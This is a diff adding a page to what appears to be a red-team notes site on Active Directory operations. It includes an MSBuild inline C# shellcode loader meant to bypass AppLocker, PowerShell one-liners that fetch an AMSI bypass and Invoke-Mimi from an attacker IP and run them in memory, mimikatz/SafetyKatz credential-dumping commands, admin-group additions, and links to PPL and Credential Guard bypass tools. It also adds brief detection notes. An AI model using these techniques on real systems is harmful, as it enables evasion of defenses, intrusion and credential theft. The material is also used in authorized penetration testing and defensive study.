+                    var VirtualAlloc = Marshal.GetDelegateForFunctionPointer&lt;AllocateVirtualMemoryDelegate&gt;(pVirtualAlloc);
+                    var CreateThread = Marshal.GetDelegateForFunctionPointer&lt;CreateThreadDelegate&gt;(pCreateThread);
+                    var WaitForSingleObject = Marshal.GetDelegateForFunctionPointer&lt;WaitForSingleObjectDelegate&gt;(pWaitForSingle);
+
+                    IntPtr hMemory = VirtualAlloc(
+                        IntPtr.Zero,
+                        (uint)shellcode.Length,
+                        0x00001000 | 0x00002000,   // MEM_COMMIT | MEM_RESERVE
+                        0x40);                      // PAGE_EXECUTE_READWRITE
+
+                    if (hMemory == IntPtr.Zero) { Log.LogError(&quot;[-] VirtualAlloc failed&quot;); return false; }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Memory allocated at 0x&quot; + hMemory.ToString(&quot;X&quot;));
+                    Marshal.Copy(shellcode, 0, hMemory, shellcode.Length);
+
+                    IntPtr hThread = CreateThread(IntPtr.Zero, 0, hMemory, IntPtr.Zero, 0, IntPtr.Zero);
+                    if (hThread == IntPtr.Zero) { Log.LogError(&quot;[-] CreateThread failed&quot;); return false; }
+
+                    Log.LogMessage(MessageImportance.High, &quot;[*] Thread started, waiting...&quot;);
+                    WaitForSingleObject(hThread, 0xFFFFFFFF);   // INFINITE
+                    Log.LogMessage(MessageImportance.High, &quot;[+] Thread finished&quot;);
+
+                    return true;
+                }
+                catch (Exception ex)
+                {
+                    Log.LogError(&quot;[-] Exception: &quot; + ex.ToString());
+                    return false;
+                }
+            }
+
+            [DllImport(&quot;kernel32&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+            private static extern IntPtr LoadLibrary([MarshalAs(UnmanagedType.LPStr)] string lpFileName);
+
+            [DllImport(&quot;kernel32&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+            private static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate IntPtr AllocateVirtualMemoryDelegate(
+                IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate IntPtr CreateThreadDelegate(
+                IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress,
+                IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+
+            [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+            private delegate uint WaitForSingleObjectDelegate(IntPtr hHandle, uint dwMilliseconds);
+        }
+        ]]&gt;
+      &lt;/Code&gt;
+    &lt;/Task&gt;
+  &lt;/UsingTask&gt;
+&lt;/Project&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>MSBuild.exe</code> is <strong>signed by Microsoft</strong> and allowed in most AppLocker policies (Windows path) → it compiles the <code>CodeTaskFactory</code> C# in memory and runs it → your code ran <strong>without an EXE/DLL on disk</strong>.</li>
+<li>The C# itself performs <strong>classic shellcode injection</strong>: <code>VirtualAlloc</code> with RWX (<code>0x40</code>) → <code>Marshal.Copy</code> for the shellcode → <code>CreateThread</code>. The shellcode comes from your web server (<code>&lt;attacker IP&gt;</code>).</li>
+<li>Alternatives with <code>AddInProcess32</code> / <code>InstallUtil</code> / <code>regsvr32</code> / <code>mshta</code> are all in <strong>UltimateAppLockerByPassList</strong>.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> <code>MSBuild.exe</code> opening a network connection or spawning an unusual child is watched by every EDR; and RWX allocation + CreateThread is one of the best-known injection signatures.</p>
+<p class="k k-defend"><strong>Detection:</strong> watch for <code>MSBuild.exe</code> launched from an unusual path/parent or making network connections; turn on AppLocker <strong>Enforce</strong> for DLLs too, not just EXEs; and WDAC is harder to get past than AppLocker.</p>
+<h2 id="AD-Operational-Tips-s17"><span class="num">7.</span> Collecting credentials quickly <a class="anchor" href="#AD-Operational-Tips-s17" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SafetyKatz"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SafetyKatz</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">if AV is running and you cannot drop a loader: AMSI bypass → mimikatz in memory → ekeys</bdi></span>
+$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;attacker IP&gt;:8008/amsibypass.txt',$false);$h.send();iex $h.responseText
+$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;attacker IP&gt;:8008/Invoke-Mimi.ps1',$false);$h.send();iex $h.responseText
+Invoke-Mimi -Command '&quot;sekurlsa::ekeys&quot;'
+
+<span class="c"># <bdi dir="ltr">SafetyKatz – secrets + elevate</bdi></span>
+SafetyKatz.exe &quot;privilege::debug&quot; &quot;token::elevate&quot; &quot;lsadump::secrets&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The first flow fetches the AMSI bypass and mimikatz as <strong>text from a web server</strong> and runs them in memory (<code>iex</code>) without writing an EXE → it avoids AV that scans files on disk. Full dumping details (LSASS, comsvcs, ekeys, DCSync, PtH, PtT) are in the <strong>Lateral Movement note</strong>, sections 5 and 6.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Any contact with LSASS is noticed (Event 10 / EDR). <code>lsadump::secrets</code> needs SYSTEM.</p>
+<h2 id="AD-Operational-Tips-s18"><span class="num">8.</span> Privileges and accounts <a class="anchor" href="#AD-Operational-Tips-s18" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">add a domain user to the local Administrators group</bdi></span>
+net localgroup Administrators &lt;DOMAIN\username&gt; /add
+
+<span class="c"># <bdi dir="ltr">add a user to a domain group</bdi></span>
+net group &quot;Domain Group&quot; &lt;DomainUser&gt; /add /domain
+
+<span class="c"># <bdi dir="ltr">any certificates in the user's store?</bdi></span>
+certutil -store My</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>net localgroup Administrators</code> gives local admin on the machine you are on (useful once you have gained privileges).</li>
+<li class="k k-tip"><strong>An important ACL note:</strong> if you move a user into an <strong>OU</strong> where you hold <strong>GenericAll / GenericWrite</strong>, the same permission is inherited on that user → you can then perform Shadow Creds / targeted Kerberoast / a password reset on it.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Group membership changes are logged (4732 / 4728).</p>
+<h2 id="AD-Operational-Tips-s19"><span class="num">9.</span> PowerShell Remoting to an IP (TrustedHosts) <a class="anchor" href="#AD-Operational-Tips-s19" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">to use PSRemoting to an IP (not a name), edit TrustedHosts</bdi></span>
+Set-Item WSMan:\localhost\Client\TrustedHosts * -Force
+Enter-PSSession &lt;IP&gt; -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Kerberos needs a name (SPN), so connecting to an <strong>IP</strong> requires NTLM/Negotiate → the target must be in TrustedHosts. Useful in the PAM trust case, when you enter production by IP.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> You are changing a setting on your own machine (not the target).</p>
+<h2 id="AD-Operational-Tips-s20"><span class="num">10.</span> Finding JEA files / tickets / tools <a class="anchor" href="#AD-Operational-Tips-s20" aria-label="Link to this section">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">JEA config files (Just Enough Administration) – may contain privileged endpoints</bdi></span>
+Get-ChildItem -Path C:\ -Recurse -Force -Include *.pssc,*.psrc -ErrorAction SilentlyContinue | Select-Object FullName,Length,LastWriteTime</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>.pssc</code> (session config) and <code>.psrc</code> (role capability) files define the JEA endpoints; reading them shows which commands/roles are available and might be used for escalation.</p>
+<h2 id="AD-Operational-Tips-s21">Bypass tooling and references <a class="anchor" href="#AD-Operational-Tips-s21" aria-label="Link to this section">#</a></h2>
+<blockquote>
+<p>Specialized tools that are updated constantly. The practical details of LSASS dumping under protection (PPL / Credential Guard / MDI) are in the <strong>Lateral Movement</strong> note, section 5.</p>
+</blockquote>
+<ul>
+<li><strong>AppLocker / WDAC:</strong> <a href="https://github.com/api0cradle/UltimateAppLockerByPassList">UltimateAppLockerByPassList</a> · <a href="https://github.com/o1mate/AppLocker-Bypass">AppLocker-Bypass</a></li>
+<li><strong>PPL (Protected Process Light):</strong> <a href="https://github.com/tastypepperoni/PPLBlade">PPLBlade</a> · <a href="https://github.com/R41N3RZUF477/PPLwindow">PPLwindow</a> · <a href="https://github.com/TwoSevenOneT/WSASS">WSASS</a> · <a href="https://unit42.paloaltonetworks.com/bypassing-windows-ppl-pplhost/">Unit42 – Bypassing PPL</a></li>
+<li><strong>Credential Guard:</strong> <a href="https://github.com/wh0amitz/BypassCredGuard">BypassCredGuard</a> · <a href="https://github.com/ricardojoserf/NativeBypassCredGuard">NativeBypassCredGuard</a></li>
+<li><strong>LSASS dump / injection:</strong> <a href="https://github.com/fortra/nanodump">nanodump</a> · <a href="https://github.com/TheWover/donut">donut</a></li>
+<li><strong>Browser credentials:</strong> <a href="https://github.com/moonD4rk/HackBrowserData">HackBrowserData</a></li>
+<li><strong>EDR recon:</strong> <a href="https://github.com/PwnDexter/Invoke-EDRChecker">Invoke-EDRChecker</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><a rel="prev" href="AD-Trusts-Cross-Forest.html"><span>Previous</span><b dir="ltr">Trusts and Cross-Forest</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
